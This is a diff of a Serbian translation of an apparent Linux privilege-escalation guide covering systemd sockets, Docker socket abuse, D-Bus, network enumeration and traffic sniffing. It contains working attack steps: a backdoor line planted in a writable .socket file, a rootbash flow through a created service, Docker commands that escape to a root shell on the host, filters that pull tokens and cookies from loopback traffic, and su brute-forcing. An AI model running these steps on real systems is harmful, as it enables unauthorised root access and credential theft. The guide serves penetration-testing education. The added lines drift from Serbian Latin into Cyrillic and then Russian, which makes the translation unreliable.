-> Jedinica koja će se aktivirati kada istekne ovaj tajmer. Argument je naziv jedinice bez sufiksa „.timer“. Ako nije naveden, podrazumevana vrednost je servis koji ima isti naziv kao jedinica tajmera, ali bez sufiksa. (Pogledajte iznad.) Preporučuje se da naziv aktivirane jedinice i naziv jedinice tajmera budu identični, osim sufiksa.
+> Jedinica koja se aktivira kada ovaj tajmer istekne. Argument je naziv jedinice čiji nastavak nije „.timer“. Ako nije navedena, podrazumevana vrednost je servis koji ima isti naziv kao jedinica tajmera, ali bez nastavka. (Pogledajte iznad.) Preporučuje se da naziv aktivirane jedinice i naziv jedinice tajmera budu isti, osim nastavka.
 
-Dakle, da biste zloupotrebili ovu dozvolu, trebalo bi da:
+Dakle, da biste zloupotrebili ovu dozvolu, potrebno je da:
 
-- Pronađete neku systemd jedinicu (kao što je `.service`) koja **izvršava binarni fajl koji može da se menja**
-- Pronađete neku systemd jedinicu koja **izvršava relativnu putanju** i imate **dozvole za pisanje nad systemd PATH** (kako biste se predstavili kao taj izvršni fajl)
+- Pronađete neku systemd jedinicu (kao što je `.service`) koja **izvršava binarnu datoteku u koju se može upisivati**
+- Pronađete neku systemd jedinicu koja **izvršava relativnu putanju** i imate **dozvolu za upis** u **systemd putanju** (da biste se lažno predstavili kao ta izvršna datoteka)
 
 **Saznajte više o tajmerima pomoću komande `man systemd.timer`.**
 
-### **Omogućavanje tajmera**
+### <span class="translation-source-anchor" id="enabling-timer"></span>**Omogućavanje tajmera**
 
 Da biste omogućili tajmer, potrebne su vam root privilegije i treba da izvršite:
 
@@ -742,38 +742,38 @@ sudo systemctl enable backu2.timer
 Created symlink /etc/systemd/system/multi-user.target.wants/backu2.timer → /lib/systemd/system/backu2.timer.
 ```
 
-Imajte na umu da se **timer** **aktivira** kreiranjem simboličke veze ka njemu na putanji `/etc/systemd/system/<WantedBy_section>.wants/<name>.timer`
+Imajte na umu da se **tajmer** **aktivira** stvaranjem simboličke veze do njega na `/etc/systemd/system/<WantedBy_section>.wants/<name>.timer`
 
-## Soketi
+## <span class="translation-source-anchor" id="sockets"></span>Soketi
 
-Unix Domain Sockets (UDS) omogućavaju **komunikaciju između procesa** na istoj ili različitim mašinama u okviru client-server modela. Za komunikaciju između računara koriste standardne Unix descriptor fajlove, a podešavaju se pomoću `.socket` fajlova.<sup>[[14]](#references)</sup>
+Unix domenski soketi (UDS) omogućavaju **komunikaciju između procesa** na istoj ili različitim mašinama u okviru modela klijent–server. Za komunikaciju između računara koriste standardne Unix datoteke deskriptora, a podešavaju se pomoću datoteka `.socket`.<sup>[[14]](#references)</sup>
 
-Soketi se mogu konfigurisati pomoću `.socket` fajlova.
+Soketi se mogu konfigurisati pomoću datoteka `.socket`.
 
-**Saznajte više o socketima pomoću komande `man systemd.socket`.** U ovom fajlu može se konfigurisati nekoliko zanimljivih parametara:
+**Saznajte više o soketima pomoću komande `man systemd.socket`.** U ovoj datoteci može se konfigurisati nekoliko zanimljivih parametara:
 
-- `ListenStream`, `ListenDatagram`, `ListenSequentialPacket`, `ListenFIFO`, `ListenSpecial`, `ListenNetlink`, `ListenMessageQueue`, `ListenUSBFunction`: Ove opcije se razlikuju, ali se njihovom zbirnom vrednošću **označava gde će socket slušati** (putanja do AF_UNIX socket fajla, IPv4/6 adresa i/ili broj porta na kojem će slušati itd.)
-- `Accept`: Prima boolean argument. Ako je **true**, za svaku dolaznu konekciju pokreće se **instanca servisa** kojoj se prosleđuje samo socket te konekcije. Ako je **false**, sami listening socketi se **prosleđuju pokrenutoj service jedinici**, a za sve konekcije pokreće se samo jedna service jedinica. Ova vrednost se zanemaruje za datagram sockete i FIFO-e, gde jedna service jedinica bezuslovno obrađuje sav dolazni saobraćaj. **Podrazumevana vrednost je false**. Zbog performansi se preporučuje da se novi daemon-i pišu tako da budu kompatibilni samo sa `Accept=no`.
-- `ExecStartPre`, `ExecStartPost`: Prima jednu ili više komandnih linija koje se **izvršavaju pre** ili **posle** kreiranja i povezivanja listening **socketâ**/FIFO-a. Prvi token komandne linije mora biti apsolutna putanja do fajla, a zatim slede argumenti za proces.
-- `ExecStopPre`, `ExecStopPost`: Dodatne **komande** koje se **izvršavaju pre** ili **posle** zatvaranja i uklanjanja listening **socketâ**/FIFO-a.
-- `Service`: Navodi ime **service** jedinice koja će se **aktivirati** pri **dolaznom saobraćaju**. Ovo podešavanje je dozvoljeno samo za sockete sa `Accept=no`. Podrazumevano se koristi servis istog imena kao socket (sa zamenjenim sufiksom). U većini slučajeva ne bi trebalo da bude potrebno koristiti ovu opciju.
+- `ListenStream`, `ListenDatagram`, `ListenSequentialPacket`, `ListenFIFO`, `ListenSpecial`, `ListenNetlink`, `ListenMessageQueue`, `ListenUSBFunction`: Ove opcije se razlikuju, ali su objedinjene kako bi **označile gde će soket osluškivati** (putanja do datoteke AF_UNIX soketa, adresa IPv4/6 i/ili broj porta na kojem će osluškivati itd.)
+- `Accept`: Prima logičku vrednost. Ako je **true**, za svaku dolaznu vezu pokreće se **instanca servisa** i prosleđuje joj se samo soket veze. Ako je **false**, svi soketi koji osluškuju **prosleđuju se pokrenutoj servisnoj jedinici**, a za sve veze pokreće se samo jedna servisna jedinica. Ova vrednost se zanemaruje kod datagramskih soketa i FIFO redova, gde jedna servisna jedinica bezuslovno obrađuje sav dolazni saobraćaj. **Podrazumevana vrednost je false**. Iz razloga performansi, preporučuje se da nove demone pišete tako da podržavaju `Accept=no`.
+- `ExecStartPre`, `ExecStartPost`: Prihvata jedan ili više komandnih redova koji se **izvršavaju pre** , odnosno **nakon** što se **soketi**/FIFO-ovi za osluškivanje **kreiraju** i povezuju, tim redosledom. Prvi token komandnog reda mora biti apsolutna putanja do datoteke, iza koje slede argumenti za proces.
+- `ExecStopPre`, `ExecStopPost`: Додатне **команде** које се **извршавају пре** или **након** слушајућих **сокета**/FIFO датотека, која се **затварају** и уклањају, редом.
+- `Service`: Наводи назив **сервисне** јединице **коју треба активирати** при **долазном саобраћају**. Ово подешавање је дозвољено само за сокете са Accept=no. Подразумевано се користи сервис истог назива као сокет (уз замену суфикса). У већини случајева не би требало да буде потребно користити ову опцију.
 
-### Upisivi .socket fajlovi
+### <span class="translation-source-anchor" id="writable-socket-files"></span>Датотеке .socket са дозволом за писање
 
-Ako pronađete **upisiv** `.socket` fajl, možete **dodati** na početak odeljka `[Socket]` nešto poput: `ExecStartPre=/home/kali/sys/backdoor`, pa će se backdoor izvršiti pre kreiranja socketa. Zato ćete **verovatno morati da sačekate da se mašina ponovo pokrene.**\
-_Imajte na umu da sistem mora da koristi konfiguraciju tog socket fajla, inače se backdoor neće izvršiti_
+Ако пронађете **уписиву** датотеку `.socket`, на почетак одељка `[Socket]` можете да **додате** нешто попут: `ExecStartPre=/home/kali/sys/backdoor`, па ће се бацкдор извршити пре креирања сокета. Зато ћете **вероватно морати да сачекате да се машина поново покрене.**\
+_Имајте на уму да систем мора да користи конфигурацију те датотеке сокета, иначе се бацкдор неће извршити_
 
-### Aktivacija socketa + upisiva putanja do jedinica (kreiranje nedostajućeg servisa)
+### <span class="translation-source-anchor" id="socket-activation--writable-unit-path-create-missing-service"></span>Активирање сокета + путања јединице са дозволом за писање (креирање недостајућег сервиса)
 
-Još jedna pogrešna konfiguracija sa ozbiljnim posledicama je:
+Још једна погрешна конфигурација са великим утицајем је:
 
-- socket jedinica sa `Accept=no` i `Service=<name>.service`
-- nedostaje referencirana service jedinica
-- napadač može da upisuje u `/etc/systemd/system` (ili neku drugu putanju za pretragu jedinica)
+- јединица сокета са `Accept=no` и `Service=<name>.service`
+- недостаје референцирана сервисна јединица
+- нападач може да уписује у `/etc/systemd/system` (или неку другу путању за претрагу јединица)
 
-U tom slučaju napadač može da kreira `<name>.service`, a zatim pokrene saobraćaj ka socketu, zbog čega će systemd učitati i izvršiti novi servis kao root.
+У том случају, нападач може да креира `<name>.service`, а затим да изазове саобраћај ка сокету како би systemd учитао и извршио нови сервис као root.
 
-Kratak tok:
+Кратак ток:
 
 ```bash
 systemctl cat vuln.socket
@@ -792,17 +792,17 @@ nc -q0 127.0.0.1 9999
 /var/tmp/rootbash -p
 ```
 
-### Upisivi soketi
+### <span class="translation-source-anchor" id="writable-sockets"></span>Сокети са дозволом за писање
 
-Ako **pronađete bilo koji upisivi soket** (_ovde govorimo o Unix soketima, a ne o konfiguracionim `.socket` fajlovima_), **možete da komunicirate** sa tim soketom i možda iskoristite ranjivost.
+Ако **откријете сокет у који можете да уписујете** (_овде говоримо о Unix сокетима, а не о конфигурационим `.socket` датотекама_), онда **можете да комуницирате** са тим сокетом и можда искористите неку рањивост.
 
-### Nabrajanje Unix soketa
+### <span class="translation-source-anchor" id="enumerate-unix-sockets"></span>Набрајање Unix сокета
 
 ```bash
 netstat -a -p --unix
 ```
 
-### Sirova veza
+### <span class="translation-source-anchor" id="raw-connection"></span>Сирова веза
 
 ```bash
 #apt-get install netcat-openbsd
@@ -813,54 +813,54 @@ nc -uU /tmp/socket #Connect to UNIX-domain datagram socket
 socat - UNIX-CLIENT:/dev/socket #connect to UNIX-domain socket, irrespective of its type
 ```
 
-**Primer eksploatacije:**
+**Пример експлоатације:**
 
 
 {{#ref}}
 ../../network-information/socket-command-injection.md
 {{#endref}}
 
-### HTTP sockets
+### <span class="translation-source-anchor" id="http-sockets"></span>HTTP сокети
 
-Imajte na umu da možda postoje **sockets koji osluškuju HTTP** zahteve (_ne mislim na .socket fajlove, već na fajlove koji funkcionišu kao unix sockets_). Ovo možete proveriti pomoću:
+Имајте на уму да можда постоје **сокети који ослушкују HTTP** захтеве (_не говорим о .socket датотекама, већ о датотекама које служе као Unix сокети_). То можете да проверите помоћу:
 
 ```bash
 curl --max-time 2 --unix-socket /path/to/socket/file http://localhost/
 ```
 
-Ako **socket odgovori HTTP** zahtevom, možete da **komunicirate** s njim i možda **iskoristite neku ranjivost**.
+Ако сокет **одговори на HTTP** захтев, онда можете да **комуницирате** са њим и можда **искористите неку рањивост**.
 
-### Docker socket koji može da se upisuje
+### <span class="translation-source-anchor" id="writable-docker-socket"></span>Docker сокет са дозволом за писање
 
-Docker socket, koji se često nalazi na putanji `/var/run/docker.sock`, kritična je datoteka koju treba zaštititi. Podrazumevano, u nju mogu da upisuju korisnik `root` i članovi grupe `docker`. Pristup za upis u ovaj socket može da dovede do eskalacije privilegija. U nastavku je objašnjeno kako se to može uraditi i koje su alternativne metode ako Docker CLI nije dostupan.
+Docker сокет, који се често налази на `/var/run/docker.sock`, критична је датотека коју треба заштитити. Podrazumevano, dozvoljeno je pisanje korisniku `root` i članovima grupe `docker`. Pristup ovoj utičnici sa dozvolom za pisanje može dovesti do eskalacije privilegija. Evo pregleda kako se to može izvesti i alternativnih metoda ako Docker CLI nije dostupan.
 
-#### **Eskalacija privilegija pomoću Docker CLI-ja**
+#### <span class="translation-source-anchor" id="privilege-escalation-with-docker-cli"></span>**Eskalacija privilegija pomoću Docker CLI-ja**
 
-Ako imate pristup za upis u Docker socket, možete da eskalirate privilegije pomoću sledećih komandi:<sup>[[15]](#references)</sup>
+Ako imate pristup Docker utičnici sa dozvolom za pisanje, privilegije možete eskalirati pomoću sledećih komandi:<sup>[[15]](#references)</sup>
 
 ```bash
 docker -H unix:///var/run/docker.sock run -v /:/host -it ubuntu chroot /host /bin/bash
 docker -H unix:///var/run/docker.sock run -it --privileged --pid=host debian nsenter -t 1 -m -u -n -i sh
 ```
 
-Ove komande omogućavaju pokretanje kontejnera sa root pristupom fajl sistemu hosta.
+Ove komande omogućavaju pokretanje kontejnera sa root pristupom sistemu datoteka hosta.
 
-#### **Direktno korišćenje Docker API-ja**
+#### <span class="translation-source-anchor" id="using-docker-api-directly"></span>**Direktno korišćenje Docker API-ja**
 
-Ako Docker CLI nije dostupan, Docker socket se i dalje može zloupotrebiti korišćenjem sirovog HTTP-a preko Unix socketa. Najpouzdaniji postupak je:
+Ako Docker CLI nije dostupan, Docker utičnica se i dalje može zloupotrebiti pomoću sirovog HTTP-a preko Unix utičnice. Najpouzdaniji postupak je:
 
-- kreirati dugotrajni pomoćni kontejner sa root direktorijumom hosta montiranim kao bind mount
-- pokrenuti ga
-- kreirati `exec` instancu unutar tog pomoćnog kontejnera
-- pokrenuti `exec` instancu i pročitati izlaz preko API-ja
+- napravite pomoćni kontejner koji dugo radi, sa root direktorijumom hosta montiranim kao bind mount
+- pokrenite ga
+- napravite `exec` instancu unutar tog pomoćnog kontejnera
+- pokrenite `exec` instancu i pročitajte izlaz preko API-ja
 
-**Izlistati Docker slike**
+**Izlistajte Docker slike**
 
 ```bash
 curl --unix-socket /var/run/docker.sock http://localhost/images/json
 ```
 
-**Kreirajte i pokrenite pomoćni kontejner**
+**Napravite i pokrenite pomoćni kontejner**
 
 ```bash
 HELPER=helper
@@ -896,31 +896,31 @@ curl --unix-socket /var/run/docker.sock \
   "http://localhost/v1.47/exec/${EXEC_ID}/start"
 ```
 
-Ovaj obrazac je obično robusniji nego da pokušavate ručno da upravljate komandom `attach` pomoću `socat` ili `nc -U`. Kada možete da kreirate pomoćni kontejner sa `/:/host`, možete da koristite dodatne instance komande `exec` za čitanje datoteka kao što je `/host/root/...`, dodavanje SSH ključeva u `/host/root/.ssh` ili menjanje datoteka za pokretanje hosta.
+Ovaj pristup je obično pouzdaniji od pokušaja ručnog upravljanja komandom `attach` pomoću `socat` ili `nc -U`. Kada možete da napravite pomoćni kontejner sa `/:/host`, možete da koristite dodatne `exec` instance za čitanje datoteka kao što je `/host/root/...`, dodavanje SSH ključeva u `/host/root/.ssh` ili izmenu datoteka za pokretanje hosta.
 
-### Ostalo
+### <span class="translation-source-anchor" id="others"></span>Остало
 
-Imajte na umu da, ako imate dozvole za pisanje u docker socket zato što ste **član grupe `docker`**, imate [**više načina za eskalaciju privilegija**](../../user-information/interesting-groups-linux-pe/index.html#docker-group). Ako [**docker API osluškuje na portu**, možda ćete moći i da ga kompromitujete](../../../network-services-pentesting/2375-pentesting-docker.md#compromising).
+Imajte na umu da, ako imate dozvole za pisanje u Docker utičnicu zato što ste **član grupe `docker`** , imate [**više načina za eskalaciju privilegija**](../../user-information/interesting-groups-linux-pe/index.html#docker-group). Ako [**Docker API osluškuje na portu** , možda ćete moći i da ga kompromitujete](../../../network-services-pentesting/2375-pentesting-docker.md#compromising).
 
-Pogledajte **još načina za izlazak iz kontejnera ili zloupotrebu okruženja za izvršavanje kontejnera radi eskalacije privilegija** na stranici:
+Pogledajte **druge načine za izlazak iz kontejnera ili zloupotrebu okruženja za izvršavanje kontejnera radi eskalacije privilegija** u odeljcima:
 
 
 {{#ref}}
 ../../containers-namespaces/container-security/
 {{#endref}}
 
-## Eskalacija privilegija pomoću Containerd-a (ctr)
+## <span class="translation-source-anchor" id="containerd-ctr-privilege-escalation"></span>Eskalacija privilegija pomoću Containerd-a (ctr)
 
-Ako otkrijete da možete da koristite komandu **`ctr`**, pročitajte sledeću stranicu jer **možda možete da je zloupotrebite za eskalaciju privilegija**:
+Ako utvrdite da možete da koristite komandu **`ctr`** , pročitajte sledeću stranicu jer **možda možete da je zloupotrebite za eskalaciju privilegija**:
 
 
 {{#ref}}
 ../../containers-namespaces/containerd-ctr-privilege-escalation.md
 {{#endref}}
 
-## Eskalacija privilegija pomoću **RunC-a**
+## <span class="translation-source-anchor" id="runc-privilege-escalation"></span>Eskalacija privilegija pomoću **RunC**
 
-Ako otkrijete da možete da koristite komandu **`runc`**, pročitajte sledeću stranicu jer **možda možete da je zloupotrebite za eskalaciju privilegija**:
+Ako možete da koristite komandu **`runc`** , pročitajte sledeću stranicu jer **možda možete da je zloupotrebite za eskalaciju privilegija**:
 
 
 {{#ref}}
@@ -929,15 +929,15 @@ Ako otkrijete da možete da koristite komandu **`runc`**, pročitajte sledeću s
 
 ## **D-Bus**
 
-D-Bus je sofisticiran **sistem za komunikaciju između procesa (IPC)** koji aplikacijama omogućava efikasnu interakciju i razmenu podataka. Osmišljen imajući u vidu savremene Linux sisteme, pruža robustan okvir za različite oblike komunikacije među aplikacijama.<sup>[[16]](#references)</sup>
+D-Bus je sofisticirani **sistem za međuprocesnu komunikaciju (IPC)** koji aplikacijama omogućava efikasnu interakciju i razmenu podataka. Osmišljen imajući u vidu savremene Linux sisteme, pruža robustan okvir za različite oblike komunikacije među aplikacijama.<sup>[[16]](#references)</sup>
 
-Ovaj sistem je svestran i podržava osnovni IPC koji unapređuje razmenu podataka između procesa, slično **unapređenim UNIX domain socket-ima**. Osim toga, omogućava emitovanje događaja ili signala, čime se olakšava neometana integracija komponenti sistema. Na primer, signal Bluetooth daemon-a o dolaznom pozivu može da podstakne muzički plejer da utiša zvuk i tako poboljša korisničko iskustvo. D-Bus podržava i sistem udaljenih objekata, koji pojednostavljuje zahteve za uslugama i pozive metoda između aplikacija, čime se pojednostavljuju procesi koji su tradicionalno bili složeni.
+Sistem je prilagodljiv i podržava osnovni IPC koji unapređuje razmenu podataka između procesa, po uzoru na **unapređene UNIX domenske sokete**. Osim toga, omogućava emitovanje događaja ili signala, čime podstiče neometanu integraciju sistemskih komponenti. Na primer, signal Bluetooth demona o dolaznom pozivu može da podstakne muzički plejer da utiša zvuk, čime se poboljšava korisničko iskustvo. Pored toga, D-Bus podržava sistem udaljenih objekata, što pojednostavljuje zahteve za uslugama i pozive metoda između aplikacija i olakšava procese koji su tradicionalno bili složeni.
 
-D-Bus koristi **model dozvole/odbijanja**, koji upravlja dozvolama za poruke (pozive metoda, emitovanje signala itd.) na osnovu ukupnog dejstva podudarnih pravila smernica. Te smernice određuju interakcije sa magistralom i mogu omogućiti eskalaciju privilegija putem zloupotrebe tih dozvola.
+D-Bus funkcioniše po **modelu dozvola i zabrana** i upravlja dozvolama za poruke (pozivi metoda, emitovanje signala itd.) na osnovu ukupnog dejstva pravila koja se podudaraju. Ove smernice određuju interakcije sa magistralom i mogu omogućiti eskalaciju privilegija iskorišćavanjem tih dozvola.
 
-U nastavku je prikazan primer takve smernice iz datoteke `/etc/dbus-1/system.d/wpa_supplicant.conf`, koja opisuje dozvole root korisnika da poseduje `fi.w1.wpa_supplicant1` i da mu šalje poruke, kao i da od njega prima poruke.
+Primer takve smernice u datoteci `/etc/dbus-1/system.d/wpa_supplicant.conf` prikazuje dozvole koje korisniku root omogućavaju da bude vlasnik usluge `fi.w1.wpa_supplicant1`, kao i da joj šalje poruke i prima ih od nje.
 
-Smernice bez navedenog korisnika ili grupe primenjuju se univerzalno, dok se smernice konteksta „default“ primenjuju na sve slučajeve koji nisu obuhvaćeni drugim konkretnim smernicama.
+Smernice bez navedenog korisnika ili grupe primenjuju se univerzalno, dok se smernice u „podrazumevanom“ kontekstu primenjuju na sve slučajeve koji nisu obuhvaćeni drugim posebnim smernicama.
 
 ```xml
 <policy user="root">
@@ -948,18 +948,18 @@ Smernice bez navedenog korisnika ili grupe primenjuju se univerzalno, dok se sme
 </policy>
 ```
 
-**Naučite kako da enumerišete i exploitujete D-Bus komunikaciju ovde:**
+**Ovde naučite kako da popišete i iskoristite D-Bus komunikaciju:**
 
 
 {{#ref}}
 ../../processes-crontab-systemd-dbus/d-bus-enumeration-and-command-injection-privilege-escalation.md
 {{#endref}}
 
-## **Mreža**
+## <span class="translation-source-anchor" id="network"></span>**Mreža**
 
-Uvek je zanimljivo enumerisati mrežu i utvrditi poziciju mašine.
+Uvek je zanimljivo popisati mrežu i utvrditi položaj mašine.
 
-### Opšta enumeracija
+### <span class="translation-source-anchor" id="generic-enumeration"></span>Opšte popisivanje
 
 ```bash
 #Hostname, hosts and DNS
@@ -1018,11 +1018,11 @@ sudo conntrack -L 2>/dev/null | head -n 20
 lsof -i
 ```
 
-Ako aktivan unos u `/etc/inetd.conf` pokreće GNU Inetutils `telnetd` kao root, proverite verziju podešenog binarnog fajla i lokalni listener, čak i kada je port vezan samo za loopback. GNU Inetutils verzije od 1.9.3 do 2.7 imale su [zaobilaženje telnet autentifikacije](https://seclists.org/oss-sec/2026/q1/89), pri kom je `USER` koji je dostavio klijent prosleđen komandi `login -f` (CVE-2026-24061). Proces ili string verzije samo su pokazatelji; proverite da li je dobavljač primenio zakrpu i koji se daemon zaista izvršava pre nego što ga smatrate ranjivim. Više detalja potražite u [Telnet vodiču](../../../network-services-pentesting/pentesting-telnet.md).
+Ako aktivna stavka `/etc/inetd.conf` pokreće GNU Inetutils `telnetd` kao root, proverite konfigurisanu verziju binarne datoteke i lokalni port koji osluškuje, čak i kada je port vezan samo za loopback. GNU Inetutils verzije od 1.9.3 do 2.7 sadržale su [zaobilaženje Telnet autentifikacije](https://seclists.org/oss-sec/2026/q1/89), pri čemu je vrednost `USER` koju je dostavio klijent prosleđivana komandi `login -f` (CVE-2026-24061). Proces ili niz verzije predstavljaju indikaciju; pre nego što zaključite da je sistem izložen, proverite da li je dobavljač primenio zakrpu i utvrdite koji je demon zaista pokrenut. Više detalja potražite u [vodiču za Telnet](../../../network-services-pentesting/pentesting-telnet.md).
 
-### Brza trijaža filtriranja odlaznog saobraćaja
+### <span class="translation-source-anchor" id="outbound-filtering-quick-triage"></span>Brza početna procena odlaznog filtriranja
 
-Ako host može da izvršava komande, ali povratne veze ne uspevaju, brzo razdvojte filtriranje DNS-a, transporta, proxy-ja i ruta:
+Ako host može da izvršava komande, ali povratne veze ne uspevaju, brzo proverite filtriranje DNS-a, transportnog saobraćaja, proksija i ruta:
 
 ```bash
 # DNS over UDP and TCP (TCP fallback often survives UDP/53 filters)
@@ -1040,9 +1040,9 @@ env | grep -iE '^(http|https|ftp|all)_proxy|no_proxy'
 curl --socks5-hostname <ip>:1080 https://ifconfig.me
 ```
 
-### Otvoreni portovi
+### <span class="translation-source-anchor" id="open-ports"></span>Otvoreni portovi
 
-Uvek proverite mrežne servise koji rade na mašini, a sa kojima niste mogli da komunicirate pre nego što ste joj pristupili:
+Uvek proverite mrežne usluge pokrenute na mašini sa kojima ranije niste mogli da stupite u interakciju:
 
 ```bash
 (netstat -punta || ss --ntpu)
@@ -1052,15 +1052,15 @@ ss -tulpn
 ss -tulpn | awk '{print $5}' | sort -u
 ```
 
-Klasifikujte listenere prema bind target-u:
+Klasifikujte portove koji osluškuju prema adresi vezivanja:
 
-- `0.0.0.0` / `[::]`: dostupni na svim lokalnim interfejsima.
-- `127.0.0.1` / `::1`: dostupni samo lokalno (dobri kandidati za tunnel/forward).
-- Konkretne interne IP adrese (npr. `10.x`, `172.16/12`, `192.168.x`, `fe80::`): obično dostupne samo iz internih segmenata.
+- `0.0.0.0` / `[::]`: dostupno na svim lokalnim mrežnim interfejsima.
+- `127.0.0.1` / `::1`: доступно только локально (подходит для туннелирования/проброса).
+- Конкретные внутренние IP-адреса (например, `10.x`, `172.16/12`, `192.168.x`, `fe80::`): обычно доступны только из внутренних сегментов.
 
-### Tok rada za trijažu servisa dostupnih samo lokalno
+### <span class="translation-source-anchor" id="local-only-service-triage-workflow"></span>Порядок проверки сервисов, доступных только локально
 
-Kada kompromitujete host, servisi vezani za `127.0.0.1` često prvi put postaju dostupni iz vašeg shell-a. Brzi lokalni tok rada je:
+После компрометации хоста сервисы, привязанные к `127.0.0.1`, часто впервые становятся доступны из вашей оболочки. Быстрый порядок действий:
 
 ```bash
 # 1) Find local listeners
@@ -1077,9 +1077,9 @@ nc 127.0.0.1 <port>
 printf 'HELP\r\n' | nc 127.0.0.1 <port>
 ```
 
-### LinPEAS kao mrežni skener (režim samo za mrežu)
+### <span class="translation-source-anchor" id="linpeas-as-a-network-scanner-network-only-mode"></span>LinPEAS в качестве сетевого сканера (только сетевой режим)
 
-Pored lokalnih PE provera, linPEAS može da radi kao namenski mrežni skener. Koristi dostupne binarne datoteke iz `$PATH` (obično `fping`, `ping`, `nc`, `ncat`) i ne instalira alate.
+Помимо локальных проверок на повышение привилегий, linPEAS может работать как специализированный сетевой сканер. Он использует доступные в `$PATH` двоичные файлы (обычно `fping`, `ping`, `nc`, `ncat`) и не устанавливает инструменты.
 
 ```bash
 # Auto-discover subnets + hosts + quick ports
@@ -1098,17 +1098,17 @@ Pored lokalnih PE provera, linPEAS može da radi kao namenski mrežni skener. Ko
 ./linpeas.sh -i 10.10.10.20 -p 21,22,80,443
 ```
 
-Ako prosledite `-d`, `-p` ili `-i` bez `-t`, linPEAS se ponaša kao čisti mrežni skener (preskačući ostatak provera za eskalaciju privilegija).
+Если указать `-d`, `-p` или `-i` без `-t`, linPEAS работает исключительно как сетевой сканер (пропуская остальные проверки на повышение привилегий).
 
-### Sniffing
+### <span class="translation-source-anchor" id="sniffing"></span>Перехват трафика
 
-Proverite da li možete da sniffujete mrežni saobraćaj. Ako možete, možda ćete uspeti da prikupite neke kredencijale.
+Проверьте, можете ли вы перехватывать трафик. Если можете, возможно, удастся получить учётные данные.
 
 ```
 timeout 1 tcpdump
 ```
 
-Brze praktične provere:
+Краткие практические проверки:
 
 ```bash
 #Can I capture without full sudo?
@@ -1119,14 +1119,14 @@ tcpdump -D
 ip -br addr
 ```
 
-Loopback (`lo`) je posebno vredan u post-exploitation fazi jer mnogi servisi dostupni samo interno tamo izlažu tokene/kolačiće/akreditive:
+Интерфейс обратной петли (`lo`) особенно ценен после эксплуатации, поскольку многие сервисы, доступные только изнутри, передают там токены, файлы cookie и учётные данные:
 
 ```bash
 sudo tcpdump -i lo -s 0 -A -n 'tcp port 80 or 8000 or 8080' \
   | egrep -i 'authorization:|cookie:|set-cookie:|x-api-key|bearer|token|csrf'
 ```
 
-Prikupi sada, parsiraj kasnije:
+Сначала захватите трафик, разберите его позже:
 
 ```bash
 sudo tcpdump -i any -s 0 -n -w /tmp/capture.pcap
@@ -1134,11 +1134,11 @@ tshark -r /tmp/capture.pcap -Y http.request \
   -T fields -e frame.time -e ip.src -e http.host -e http.request.uri
 ```
 
-## Korisnici
+## <span class="translation-source-anchor" id="users"></span>Корисници
 
-### Opšta enumeracija
+### <span class="translation-source-anchor" id="generic-enumeration-1"></span>Общее перечисление
 
-Proverite **ko** ste, koje **privilegije** imate, koji **korisnici** postoje u sistemima, koji mogu da se **prijave** i koji imaju **root privilegije:**
+Проверьте, **кто** вы, какие у вас **привилегии** , какие **пользователи** есть в системе, кто из них может **войти в систему** и у кого есть **привилегии root:**
 
 ```bash
 #Info about me
@@ -1165,23 +1165,23 @@ for i in $(cut -d":" -f1 /etc/passwd 2>/dev/null);do id $i;done 2>/dev/null | so
 gpg --list-keys 2>/dev/null
 ```
 
-### Veliki UID
+### <span class="translation-source-anchor" id="big-uid"></span>Большой UID
 
-Neke verzije Linuxa bile su pogođene greškom koja korisnicima sa **UID > INT_MAX** omogućava eskalaciju privilegija. Više informacija: [ovde](https://gitlab.freedesktop.org/polkit/polkit/issues/74), [ovde](https://github.com/mirchr/security-research/blob/master/vulnerabilities/CVE-2018-19788.sh) i [ovde](https://twitter.com/paragonsec/status/1071152249529884674).<sup>[[33]](#references)[[34]](#references)[[35]](#references)</sup>\
-**Iskoristite je** pomoću: **`systemd-run -t /bin/bash`**
+В некоторых версиях Linux была ошибка, позволявшая пользователям с **UID > INT_MAX** повышать привилегии. Подробнее: [здесь](https://gitlab.freedesktop.org/polkit/polkit/issues/74), [здесь](https://github.com/mirchr/security-research/blob/master/vulnerabilities/CVE-2018-19788.sh) и [здесь](https://twitter.com/paragonsec/status/1071152249529884674).<sup>[[33]](#references)[[34]](#references)[[35]](#references)</sup>\
+**Используйте уязвимость** с помощью команды: **`systemd-run -t /bin/bash`**
 
-### Grupe
+### <span class="translation-source-anchor" id="groups"></span>Группы
 
-Proverite da li ste **član neke grupe** koja bi mogla da vam omogući root privilegije:
+Проверьте, не **состоите ли вы в какой-либо группе** , которая может дать вам привилегии root:
 
 
 {{#ref}}
 ../../user-information/interesting-groups-linux-pe/
 {{#endref}}
 
-### Međuspremnik
+### <span class="translation-source-anchor" id="clipboard"></span>Буфер обмена
 
-Proverite da li se u međuspremniku nalazi nešto zanimljivo (ako je moguće)
+Проверьте, нет ли в буфере обмена чего-нибудь интересного (если это возможно)
 
 ```bash
 if [ `which xclip 2>/dev/null` ]; then
@@ -1194,37 +1194,37 @@ if [ `which xclip 2>/dev/null` ]; then
   fi
 ```
 
-### Politika lozinki
+### <span class="translation-source-anchor" id="password-policy"></span>Политика лозинки
 
 ```bash
 grep "^PASS_MAX_DAYS\|^PASS_MIN_DAYS\|^PASS_WARN_AGE\|^ENCRYPT_METHOD" /etc/login.defs
 ```
 
-### Poznate lozinke
+### <span class="translation-source-anchor" id="known-passwords"></span>Poznate lozinke
 
-Ako **znate neku lozinku** iz okruženja, **pokušajte da se prijavite kao svaki korisnik** koristeći tu lozinku.
+Ako **znate neku lozinku** u okruženju, **pokušajte da se prijavite kao svaki korisnik** koristeći tu lozinku.
 
-### Su Brute
+### <span class="translation-source-anchor" id="su-brute"></span>Su brute-force
 
-Ako vam ne smeta da napravite mnogo buke, a binarne datoteke `su` i `timeout` postoje na računaru, možete pokušati da brute-force-ujete korisnike pomoću alata [su-bruteforce](https://github.com/carlospolop/su-bruteforce).\
-[**Linpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) sa parametrom `-a` takođe pokušava da brute-force-uje korisnike.
+Ako vam ne smeta da pravite mnogo buke, a na računaru postoje binarni fajlovi `su` i `timeout`, možete pokušati da brute-force napadom otkrijete lozinku korisnika pomoću alata [su-bruteforce](https://github.com/carlospolop/su-bruteforce).\
+Alat [**Linpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) sa parametrom `-a` takođe pokušava da brute-force napadom otkrije lozinke korisnika.
 
-## Zloupotreba $PATH sa dozvolom za upis
+## <span class="translation-source-anchor" id="writable-path-abuses"></span>Zloupotreba upisivog PATH-a
 
-### $PATH
+### <span class="translation-source-anchor" id="path-1"></span>$PATH
 
